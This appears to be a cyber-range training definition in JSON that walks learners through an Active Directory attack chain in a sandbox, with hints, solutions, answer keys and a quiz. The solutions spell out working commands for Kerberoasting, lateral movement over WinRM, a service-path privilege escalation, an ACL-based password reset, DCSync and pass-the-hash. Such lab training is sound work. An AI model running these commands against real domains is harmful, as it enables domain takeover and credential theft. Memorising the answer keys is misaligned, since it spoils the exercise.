@@ -1,0 +1,536 @@
+{
+  "title": "CyberRangeCZ Platform - AD Attack Chain Training (terminal)",
+  "description": "A hands-on Active Directory attack chain: domain enumeration, Kerberoasting, lateral movement, local privilege escalation, ACL abuse, account takeover, DCSync and pass-the-hash against a Windows domain.",
+  "prerequisites": [
+    "Basic Linux command line (Kali Linux)",
+    "Basic networking concepts (IP addresses, ports, protocols)"
+  ],
+  "outcomes": [
+    "Enumerate an Active Directory domain with leaked low-privileged credentials",
+    "Perform and crack a Kerberoasting attack (impacket + hashcat)",
+    "Move laterally to a domain-joined workstation (WinRM/SMB)",
+    "Escalate privileges locally via a misconfigured Windows service (unquoted path)",
+    "Map and abuse Active Directory ACLs (GenericAll) with bloodyAD",
+    "Perform DCSync to dump domain credential hashes (secretsdump)",
+    "Use a dumped NTLM hash for pass-the-hash authentication"
+  ],
+  "state": "UNRELEASED",
+  "levels": [
+    {
+      "title": "Info",
+      "level_type": "INFO_LEVEL",
+      "order": 0,
+      "estimated_duration": 0,
+      "minimal_possible_solve_time": null,
+      "content": "# AD Attack Chain - Summary\n\nYou are a penetration tester hired by **CorpLocal s.r.o.**, a small company that recently migrated its file sharing and SQL infrastructure to an on-premise **Active Directory** domain called **corp.local**. Your engagement scope allows you to start from a single leaked set of low-privileged credentials and simulate a full attack chain up to domain compromise.\n\n**Note**: It is recommended to use the Chrome browser. In case you run into difficulties with submitting the answer, try to Log out and Log in again.\n\n| Level | Level Name | Level Type |\n|:------:|------| ------ |\n| 1. | Info | Info |\n| 2. | Get Access | Access |\n| 3. | Domain Enumeration | Training |\n| 4. | Kerberoasting | Training |\n| 5. | Lateral Movement | Training |\n| 6. | Local Privilege Escalation | Training |\n| 7. | Attack Path Mapping | Training |\n| 8. | Account Takeover and DCSync | Training |\n| 9. | Pass the Hash | Training |\n| 10. | Test | Assessment |\n| 11. | Feedback | Assessment |\n\n## The network\n\n| Host | Role | OS | IP |\n|------|------|----|----|\n| `attacker` | Your attack workstation | Kali Linux | 192.168.50.23 |\n| `dc` | Domain controller **DC01.corp.local** | Windows Server 2025 | 192.168.40.10 |\n| `member` | Workstation **WS01.corp.local** | Windows 10 | 192.168.40.20 |\n\nThe corp network (192.168.40.0/24) is only reachable from your Kali workstation - everything in this training is done from there.\n\n## The chain\n\n1. **Domain Enumeration** - use leaked `intern` credentials to explore the domain and find a service account.\n2. **Kerberoasting** - request and crack a service ticket to recover the account's password.\n3. **Lateral Movement** - use the credentials to access the workstation WS01 over WinRM.\n4. **Local Privilege Escalation** - abuse a misconfigured service to become administrator on WS01.\n5. **Attack Path Mapping** - discover that the service account can fully control another domain account.\n6. **Account Takeover and DCSync** - reset the protected account's password and replicate all domain secrets.\n7. **Pass the Hash** - authenticate to the domain controller using only the dumped hash.\n\n## Disclaimer\n\nThis game is for educational purposes only. The techniques taught here are used by real attackers, but this sandbox is a fully isolated lab. Do not point these techniques at networks you do not own or have written permission to test.\n"
+    },
+    {
+      "title": "Get Access",
+      "level_type": "ACCESS_LEVEL",
+      "order": 1,
+      "estimated_duration": 0,
+      "minimal_possible_solve_time": null,
+      "passkey": "start",
+      "cloud_content": "Your first task is to access your attack workstation. After you have successfully connected, submit the answer **`start`**.\n\n### Sandbox access\n1. In the topology overview on the right, right-click on **`attacker`** and then click on **`Open console`**, and a new pop-up window will appear.\n2. Login with username **`kali`** and password **`kali`**.\n\n### Verify connectivity\n\nFrom the Kali terminal, check that you can reach both Windows machines:\n\n- `ping -c 2 192.168.40.10` (the domain controller)\n- `ping -c 2 192.168.40.20` (the workstation)\n\nAlternatively, you can use SSH to connect to the machine. SSH access makes it easier to copy-paste commands and flags, but requires more steps to set up. See [documentation](https://docs.platform.cyberrange.cz/user-guide-advanced/sandboxes/sandbox-access/#user-access) for more details.",
+      "local_content": "This sandbox has not been tested for use with local sandbox."
+    },
+    {
+      "title": "Domain Enumeration",
+      "level_type": "TRAINING_LEVEL",
+      "order": 2,
+      "estimated_duration": 10,
+      "minimal_possible_solve_time": 1,
+      "answer": "sqlservice",
+      "answer_variable_name": null,
+      "content": "During the pre-engagement phase your team obtained leaked credentials for a newly hired intern: **`corp.local\\intern`** with password **`Password123`**.\n\nThe domain controller is **DC01.corp.local** at **192.168.40.10**. Your first task is to enumerate the domain with these credentials and find the account under which the company's SQL Server service runs. There is a hidden file share on the domain controller that contains an IT note mentioning it.\n\n**The answer is the account name (sAMAccountName) of the SQL service account.**\n",
+      "solution": "1. Enumerate the shares on the domain controller with **`netexec smb 192.168.40.10 -u intern -p Password123 --shares`**. Among the shares you will find a hidden share named **`FINANCE$`**.\n\n2. List and read its contents:\n\n```\nsmbclient '//192.168.40.10/FINANCE$' -U 'CORP/intern%Password123'\nls\nprompt off\nget note.txt\nexit\n```\n\n3. The note says the SQL service runs as the domain account **`sqlservice`** (with SPN `MSSQLSvc/DC01.corp.local:1433`).\n\n4. Submit **`sqlservice`** as the answer.",
+      "solution_penalized": true,
+      "hints": [
+        {
+          "title": "Enumerating SMB with credentials",
+          "content": "**netexec** (formerly crackmapexec) can enumerate SMB shares, users and groups of a Windows host: **`netexec smb <ip> -u <user> -p <pass> --shares`**. Hidden shares end with a `$` and are easy to miss in a normal listing.",
+          "hint_penalty": 20,
+          "order": 0
+        },
+        {
+          "title": "Browsing a share",
+          "content": "Use **smbclient** to browse a share: **`smbclient //<ip>/<share> -U 'DOMAIN/user%password'`**, then **`ls`** to list files and **`get <file>`** to download one. Try **`smbclient --help`** or a search engine for details.",
+          "hint_penalty": 15,
+          "order": 1
+        }
+      ],
+      "incorrect_answer_limit": 10,
+      "attachments": [],
+      "max_score": 50,
+      "variant_answers": false,
+      "reference_solution": [],
+      "mitre_techniques": [
+        {
+          "technique_key": "TA0007.T1087"
+        },
+        {
+          "technique_key": "TA0009.T1135"
+        }
+      ],
+      "expected_commands": [
+        "netexec",
+        "smbclient"
+      ],
+      "commands_required": true
+    },
+    {
+      "title": "Kerberoasting",
+      "level_type": "TRAINING_LEVEL",
+      "order": 3,
+      "estimated_duration": 15,
+      "minimal_possible_solve_time": 1,
+      "answer": "password1",
+      "answer_variable_name": null,
+      "content": "You know that **`sqlservice`** has a Service Principal Name (SPN) registered. Any domain user can request a Kerberos service ticket for an SPN - and the ticket is encrypted with the password hash of the service account. If the password is weak, the ticket can be cracked offline. This attack is called **Kerberoasting**.\n\nRequest the ticket for `sqlservice` as `intern`, crack it with **hashcat**, and submit the **recovered plaintext password**.\n",
+      "solution": "1. Request service tickets for all SPN-containing accounts using impacket:\n\n```\nimpacket-GetUserSPNs.py corp.local/intern:Password123 -dc-ip 192.168.40.10 -request -outputfile kerberoast.txt\n```\n\nThe output file contains a hash for `sqlservice` (hash mode **13100**, Kerberos 5 TGS-REP etype 23).\n\n2. Crack it with hashcat and a wordlist (rockyou.txt on Kali, or the sandbox fallback **/usr/share/wordlists/lab-wordlist.txt**):\n\n```\nhashcat -m 13100 kerberoast.txt /usr/share/wordlists/rockyou.txt\n```\n\n(use **`hashcat -m 13100 kerberoast.txt --show`** to display cracked candidates.)\n\n3. The recovered password is **`password1`**. Submit it as the answer.",
+      "solution_penalized": true,
+      "hints": [
+        {
+          "title": "Requesting service tickets",
+          "content": "The impacket script **`impacket-GetUserSPNs.py`** finds accounts with SPNs and, with the **`-request`** flag, asks the domain controller for service tickets for them. You authenticate as the low-privileged user: **`corp.local/intern:Password123`**, and point it at the DC with **`-dc-ip 192.168.40.10`**.",
+          "hint_penalty": 25,
+          "order": 0
+        },
+        {
+          "title": "Cracking the ticket",
+          "content": "Kerberos TGS tickets cracked by hashcat use **mode 13100**. On Kali, the wordlist **rockyou.txt** is usually available compressed at **/usr/share/wordlists/rockyou.txt.gz** - decompress it with **`gunzip -k`** (or find it already extracted). If rockyou is not present, this sandbox provides a small fallback list at **/usr/share/wordlists/lab-wordlist.txt**. Full command: **`hashcat -m 13100 kerberoast.txt /usr/share/wordlists/rockyou.txt`**.",
+          "hint_penalty": 25,
+          "order": 1
+        }
+      ],
+      "incorrect_answer_limit": 10,
+      "attachments": [],
+      "max_score": 100,
+      "variant_answers": false,
+      "reference_solution": [],
+      "mitre_techniques": [
+        {
+          "technique_key": "TA0006.T1558.003"
+        }
+      ],
+      "expected_commands": [
+        "impacket",
+        "hashcat"
+      ],
+      "commands_required": true
+    },
+    {
+      "title": "Lateral Movement",
+      "level_type": "TRAINING_LEVEL",
+      "order": 4,
+      "estimated_duration": 10,
+      "minimal_possible_solve_time": 1,
+      "answer": null,
+      "answer_variable_name": "member_flag",
+      "content": "The service account **`sqlservice`** (password **`password1`**) is also allowed to log on to the workstation **WS01.corp.local** at **192.168.40.20**, where the SQL client tooling lives. There is a flag file in **`C:\\Users\\Public\\member_flag.txt`**.\n\nUse the credentials to get a remote shell on WS01 and read the flag. **The answer is the content of the flag file.**\n",
+      "solution": "1. Verify the credentials work over WinRM:\n\n```\nnetexec winrm 192.168.40.20 -u sqlservice -p password1\n```\n\n2. Get an interactive shell with **evil-winrm**:\n\n```\nevil-winrm -i 192.168.40.20 -u sqlservice -p password1\n```\n\n3. Read the flag: **`type C:\\Users\\Public\\member_flag.txt`** (or **`cat`** works in evil-winrm too).\n\n4. Submit the flag content as the answer (**`${ANSWER}`**).",
+      "solution_penalized": true,
+      "hints": [
+        {
+          "title": "Remote shells over WinRM",
+          "content": "Windows machines expose **WinRM** (ports 5985/5986). **`netexec winrm <ip> -u <user> -p <pass>`** tests credentials and can run commands; **evil-winrm** gives a full interactive PowerShell-like shell.",
+          "hint_penalty": 25,
+          "order": 0
+        },
+        {
+          "title": "Reading files in a Windows shell",
+          "content": "Inside the shell, use the Windows command **`type <path>`** (like `cat` on Linux) to print a file, e.g. **`type C:\\Users\\Public\\member_flag.txt`**.",
+          "hint_penalty": 15,
+          "order": 1
+        }
+      ],
+      "incorrect_answer_limit": 10,
+      "attachments": [],
+      "max_score": 100,
+      "variant_answers": true,
+      "reference_solution": [],
+      "mitre_techniques": [
+        {
+          "technique_key": "TA0008.T1021.006"
+        },
+        {
+          "technique_key": "TA0008.T1021.002"
+        }
+      ],
+      "expected_commands": [
+        "netexec",
+        "evil-winrm"
+      ],
+      "commands_required": true
+    },
+    {
+      "title": "Local Privilege Escalation",
+      "level_type": "TRAINING_LEVEL",
+      "order": 5,
+      "estimated_duration": 15,
+      "minimal_possible_solve_time": 1,
+      "answer": null,
+      "answer_variable_name": "privesc_flag",
+      "content": "On WS01 there is a third-party service called **`LabSync`** that runs as **NT AUTHORITY\\SYSTEM**. Its configuration is misconfigured in a classic way, and the directory holding its binary is writable by all users.\n\nThe flag for this level is in **`C:\\ProgramData\\privesc_flag.txt`**, which only **Administrators** can read. Escalate from `sqlservice` to an administrator on WS01 and read it.\n\n**The answer is the content of the flag file.**\n",
+      "solution": "1. Inspect the service: **`sc.exe qc LabSync`**. Its binary path is **`C:\\Lab\\lab sync\\sync.exe`** - an **unquoted path with spaces**, and any authenticated user can write to **`C:\\Lab`**.\n\n2. Two classic options:\n\n   **Option A - point the service at a payload** (service runs as SYSTEM):\n\n   ```\n   sc.exe stop LabSync\n   sc.exe config LabSync binPath= \"cmd /c net localgroup administrators sqlservice /add\"\n   sc.exe start LabSync\n   ```\n\n   The service will report a start failure, but the command runs as SYSTEM and adds `sqlservice` to the local Administrators group.\n\n   **Option B - drop an executable** at `C:\\Lab\\lab.exe` (the unquoted path tries `C:\\Lab\\lab.exe` first) - e.g. copy `cmd.exe` there; the service then runs it as SYSTEM.\n\n3. **Reconnect** to WS01 (new evil-winrm session) so you get an elevated token, verify with **`whoami /groups`**.\n\n4. Read the flag: **`type C:\\ProgramData\\privesc_flag.txt`** and submit its content (**`${ANSWER}`**).",
+      "solution_penalized": true,
+      "hints": [
+        {
+          "title": "Inspecting services",
+          "content": "**`sc.exe qc <service>`** shows the service configuration including **BINARY_PATH_NAME**. Check whether the path is quoted, and whether the folders in the path grant write access to your user (**`icacls \"C:\\Lab\"`**). Tools like **winpeas** or the LabSync service name may also give hints.",
+          "hint_penalty": 25,
+          "order": 0
+        },
+        {
+          "title": "Unquoted service paths",
+          "content": "When a service binary path contains spaces but no quotes, Windows tries each prefix: `C:\\Lab\\lab.exe`, then `C:\\Lab\\lab sync\\sync.exe`. If you can write `C:\\Lab\\lab.exe` (or reconfigure the service with **`sc.exe config`**), it will be executed as the service account - here **SYSTEM**. Remember to open a **new session** afterwards so the group membership applies.",
+          "hint_penalty": 40,
+          "order": 1
+        }
+      ],
+      "incorrect_answer_limit": 10,
+      "attachments": [],
+      "max_score": 100,
+      "variant_answers": true,
+      "reference_solution": [],
+      "mitre_techniques": [
+        {
+          "technique_key": "TA0004.T1574.009"
+        },
+        {
+          "technique_key": "TA0004.T1078"
+        }
+      ],
+      "expected_commands": [
+        "sc",
+        "net",
+        "type"
+      ],
+      "commands_required": true
+    },
+    {
+      "title": "Attack Path Mapping",
+      "level_type": "TRAINING_LEVEL",
+      "order": 6,
+      "estimated_duration": 10,
+      "minimal_possible_solve_time": 1,
+      "answer": "svc_backup",
+      "answer_variable_name": null,
+      "content": "You have a foothold on WS01, but the real prize is the domain. In Active Directory, security is defined by **ACLs on objects**: an account can be granted rights over *other* accounts (reset their password, add them to groups, ...).\n\nUsing the **`sqlservice`** credentials, enumerate which domain objects `sqlservice` is allowed to fully control (**GenericAll**). One ordinary-looking account stands out.\n\n**The answer is the sAMAccountName of that account.**\n",
+      "solution": "1. Start **bloodyAD** against the DC:\n\n```\nbloodyAD --host 192.168.40.10 -d corp.local -u sqlservice -p password1\n```\n\n2. Inside the bloodyAD shell, list objects the current user can write to:\n\n```\nget writable -o useronly\n```\n\n(or use **pywerview**: `pywerview get-objectacl` / `get-netuser` style commands, or **BloodHound** collection.)\n\n3. The output lists **`svc_backup`** - `sqlservice` has **GenericAll** over it, which allows resetting its password.\n\n4. Submit **`svc_backup`** as the answer.",
+      "solution_penalized": true,
+      "hints": [
+        {
+          "title": "Listing writable objects",
+          "content": "**bloodyAD** (pip package) has a shell command **`get writable`** that enumerates AD objects the current user has rights over - with **`-o useronly`** it limits results to user accounts. Look for **GenericAll** in the detailed output (**`--detail`**).",
+          "hint_penalty": 30,
+          "order": 0
+        },
+        {
+          "title": "Alternative tools",
+          "content": "**pywerview** (`get-objectacl`, `get-netgroupmembership`) and **BloodHound** (`bloodhound-python` / `get bloodhound` in bloodyAD) can also map AD permissions. Any of them will reveal the GenericAll relationship.",
+          "hint_penalty": 20,
+          "order": 1
+        }
+      ],
+      "incorrect_answer_limit": 10,
+      "attachments": [],
+      "max_score": 50,
+      "variant_answers": false,
+      "reference_solution": [],
+      "mitre_techniques": [
+        {
+          "technique_key": "TA0007.T1087.002"
+        },
+        {
+          "technique_key": "TA0043.T1592"
+        }
+      ],
+      "expected_commands": [
+        "bloodyAD",
+        "pywerview"
+      ],
+      "commands_required": true
+    },
+    {
+      "title": "Account Takeover and DCSync",
+      "level_type": "TRAINING_LEVEL",
+      "order": 7,
+      "estimated_duration": 15,
+      "minimal_possible_solve_time": 1,
+      "answer": "DF3B6C24A2E0D168C52865F45FCA9C58",
+      "answer_variable_name": null,
+      "content": "The account **`svc_backup`** is used by the company's backup infrastructure - which means it holds **replication rights** on the domain (the rights needed to back up directory data). Anyone who controls `svc_backup` can ask the domain controller to replicate **all** secrets - this is the **DCSync** attack.\n\n1. Use your **GenericAll** right over `svc_backup` (bloodyAD: `set password svc_backup <newpassword>`) to take over the account.\n2. Use **impacket-secretsdump** with the new credentials and **`-just-dc-user Administrator`** to replicate the secrets.\n\n**The answer is the NTLM hash of the `Administrator` account shown by secretsdump.**\n",
+      "solution": "1. Reset the password of `svc_backup` (choose any strong password, e.g. `Takeover123!`):\n\n```\nbloodyAD --host 192.168.40.10 -d corp.local -u sqlservice -p password1\nset password svc_backup 'Takeover123!'\n```\n\n2. DCSync with impacket (replicate only the Administrator account to keep the output small):\n\n```\nimpacket-secretsdump.py 'corp.local/svc_backup:Takeover123!@192.168.40.10' -just-dc-user Administrator\n```\n\nReplace `Takeover123!` with the password you chose. secretsdump will print a line like:\n\n```\ncorp.local\\Administrator:500:...:DF3B6C24A2E0D168C52865F45FCA9C58:::\n```\n\n3. Submit the 32-hex-character **NTLM hash** (`DF3B6C24A2E0D168C52865F45FCA9C58` - the hash of the lab's fixed Administrator password) as the answer.\n\n**Detection note**: DCSync generates Event ID 4662 with properties containing `1131f6aa-9c07-11d1-f79f-00c04fc2dcd2` (DS-Replication-Get-Changes) on the DC - blue teams hunt for exactly this.",
+      "solution_penalized": true,
+      "hints": [
+        {
+          "title": "Resetting a password with GenericAll",
+          "content": "In the bloodyAD shell: **`set password <target> '<newpassword>'`**. GenericAll on a user object includes the right to reset its password - no old password needed.",
+          "hint_penalty": 25,
+          "order": 0
+        },
+        {
+          "title": "DCSync with secretsdump",
+          "content": "**`impacket-secretsdump.py 'domain/user:pass@dc-ip'`** performs DCSync via the MS-DRSR protocol. Use **`-just-dc-user Administrator`** to dump only one account, or **`-just-dc`** for everything. The NTLM hash is the part after the second colon in the `user:500:LM:NTLM:::` line.",
+          "hint_penalty": 30,
+          "order": 1
+        }
+      ],
+      "incorrect_answer_limit": 10,
+      "attachments": [],
+      "max_score": 100,
+      "variant_answers": false,
+      "reference_solution": [],
+      "mitre_techniques": [
+        {
+          "technique_key": "TA0003.T1098"
+        },
+        {
+          "technique_key": "TA0006.T1003.006"
+        }
+      ],
+      "expected_commands": [
+        "bloodyAD",
+        "impacket"
+      ],
+      "commands_required": true
+    },
+    {
+      "title": "Pass the Hash",
+      "level_type": "TRAINING_LEVEL",
+      "order": 8,
+      "estimated_duration": 10,
+      "minimal_possible_solve_time": 1,
+      "answer": null,
+      "answer_variable_name": "domain_flag",
+      "content": "You now hold the **NTLM hash of the domain Administrator** - you never needed the plaintext password. With **pass-the-hash**, tools can authenticate with the hash directly.\n\nThe final flag of this training is on the domain controller at **`C:\\Users\\Administrator\\Desktop\\domain_flag.txt`** (192.168.40.10). Authenticate to the DC using the hash and retrieve it.\n\n**The answer is the content of the flag file.**\n",
+      "solution": "1. Verify hash-based authentication:\n\n```\nnetexec smb 192.168.40.10 -u Administrator -H DF3B6C24A2E0D168C52865F45FCA9C58\n```\n\n2. Mount the admin share **C$** with impacket (hash auth, no password needed):\n\n```\nimpacket-smbclient -hashes :DF3B6C24A2E0D168C52865F45FCA9C58 'Administrator@192.168.40.10'\n```\n\n(The leading colon means \"use this NTLM hash, empty LM hash\".)\n\n3. Inside impacket-smbclient: **`use C:`**, **`cd Users\\Administrator\\Desktop`**, **`get domain_flag.txt`**, then read it locally with **`cat domain_flag.txt`**.\n\n4. Submit the flag content as the answer (**`${ANSWER}`**).",
+      "solution_penalized": true,
+      "hints": [
+        {
+          "title": "Authenticating with a hash",
+          "content": "**netexec** accepts hashes with **`-H <NTLM>`** instead of `-p`. **impacket** tools accept **`-hashes [LM:]NTLM`** (use `:NTLM` when there is no LM hash). Domain admins can access admin shares (C$, ADMIN$) on domain controllers over SMB.",
+          "hint_penalty": 30,
+          "order": 0
+        },
+        {
+          "title": "Alternative: PsExec-style execution",
+          "content": "If you prefer a shell over file access, **`impacket-psexec -hashes :<NTLM> Administrator@192.168.40.10`** gives a SYSTEM shell on the DC, from where you can **`type C:\\Users\\Administrator\\Desktop\\domain_flag.txt`**.",
+          "hint_penalty": 20,
+          "order": 1
+        }
+      ],
+      "incorrect_answer_limit": 10,
+      "attachments": [],
+      "max_score": 100,
+      "variant_answers": true,
+      "reference_solution": [],
+      "mitre_techniques": [
+        {
+          "technique_key": "TA0008.T1550.002"
+        }
+      ],
+      "expected_commands": [
+        "netexec",
+        "impacket"
+      ],
+      "commands_required": true
+    },
+    {
+      "title": "Test",
+      "level_type": "ASSESSMENT_LEVEL",
+      "order": 9,
+      "estimated_duration": 5,
+      "minimal_possible_solve_time": null,
+      "questions": [
+        {
+          "question_type": "MCQ",
+          "text": "Which hashcat mode is used to crack Kerberoasted Kerberos 5 TGS tickets?",
+          "points": 100,
+          "penalty": 0,
+          "order": 0,
+          "answer_required": true,
+          "choices": [
+            {
+              "text": "1000 (NTLM)",
+              "correct": false,
+              "order": 0
+            },
+            {
+              "text": "13100 (Kerberos 5 TGS-REP etype 23)",
+              "correct": true,
+              "order": 1
+            },
+            {
+              "text": "1400 (SHA-256)",
+              "correct": false,
+              "order": 2
+            },
+            {
+              "text": "22000 (WPA)",
+              "correct": false,
+              "order": 3
+            }
+          ]
+        },
+        {
+          "question_type": "MCQ",
+          "text": "Which Active Directory right allowed sqlservice to reset the password of svc_backup?",
+          "points": 100,
+          "penalty": 0,
+          "order": 1,
+          "answer_required": true,
+          "choices": [
+            {
+              "text": "GenericWrite",
+              "correct": false,
+              "order": 0
+            },
+            {
+              "text": "GenericAll",
+              "correct": true,
+              "order": 1
+            },
+            {
+              "text": "ResetPassword (DS-Replication-Get-Changes)",
+              "correct": false,
+              "order": 2
+            },
+            {
+              "text": "SeDebugPrivilege",
+              "correct": false,
+              "order": 3
+            }
+          ]
+        },
+        {
+          "question_type": "FFQ",
+          "text": "What was the name of the hidden share found during domain enumeration?",
+          "points": 100,
+          "penalty": 0,
+          "order": 2,
+          "answer_required": true,
+          "choices": [
+            {
+              "text": "FINANCE$",
+              "correct": true,
+              "order": 0
+            }
+          ]
+        },
+        {
+          "question_type": "EMI",
+          "text": "Match each technique with the tool typically used for it.",
+          "points": 100,
+          "penalty": 0,
+          "order": 3,
+          "answer_required": true,
+          "extended_matching_options": [
+            {
+              "text": "impacket-GetUserSPNs.py",
+              "order": 0
+            },
+            {
+              "text": "bloodyAD",
+              "order": 1
+            },
+            {
+              "text": "impacket-secretsdump.py",
+              "order": 2
+            },
+            {
+              "text": "netexec -H",
+              "order": 3
+            }
+          ],
+          "extended_matching_statements": [
+            {
+              "text": "Requesting Kerberos service tickets for SPN-holding accounts",
+              "order": 0,
+              "correct_option_order": 0
+            },
+            {
+              "text": "Enumerating and abusing AD object ACLs",
+              "order": 1,
+              "correct_option_order": 1
+            },
+            {
+              "text": "Replicating domain secrets via MS-DRSR",
+              "order": 2,
+              "correct_option_order": 2
+            },
+            {
+              "text": "Pass-the-hash authentication",
+              "order": 3,
+              "correct_option_order": 3
+            }
+          ]
+        }
+      ],
+      "instructions": "A short test covering the attack chain.",
+      "assessment_type": "TEST"
+    },
+    {
+      "title": "Feedback",
+      "level_type": "ASSESSMENT_LEVEL",
+      "order": 10,
+      "estimated_duration": 5,
+      "minimal_possible_solve_time": null,
+      "questions": [
+        {
+          "question_type": "EMI",
+          "text": "Do you agree that... ?",
+          "points": 0,
+          "penalty": 0,
+          "order": 0,
+          "answer_required": true,
+          "extended_matching_options": [
+            {
+              "text": "Very much",
+              "order": 0
+            },
+            {
+              "text": "A little bit",
+              "order": 1
+            },
+            {
+              "text": "Not really",
+              "order": 2
+            },
+            {
+              "text": "Not at all",
+              "order": 3
+            }
+          ],
+          "extended_matching_statements": [
+            {
+              "text": "The attack chain matched a realistic red-team engagement",
+              "order": 0
+            },
+            {
+              "text": "The difficulty progression was appropriate",
+              "order": 1
+            },
+            {
+              "text": "I understand how to defend against these techniques",
+              "order": 2
+            }
+          ]
+        },
+        {
+          "question_type": "FFQ",
+          "text": "How would you improve this training? Which AD techniques would you like to see added (e.g. ADCS/ESC1, Silver Tickets, mDNS spoofing)?",
+          "points": 0,
+          "penalty": 0,
+          "order": 1,
+          "answer_required": false
+        }
+      ],
+      "instructions": "Please answer the questions. The last question is voluntary.",
+      "assessment_type": "QUESTIONNAIRE"
+    }
+  ],
+  "estimated_duration": 95,
+  "variant_sandboxes": false
+}
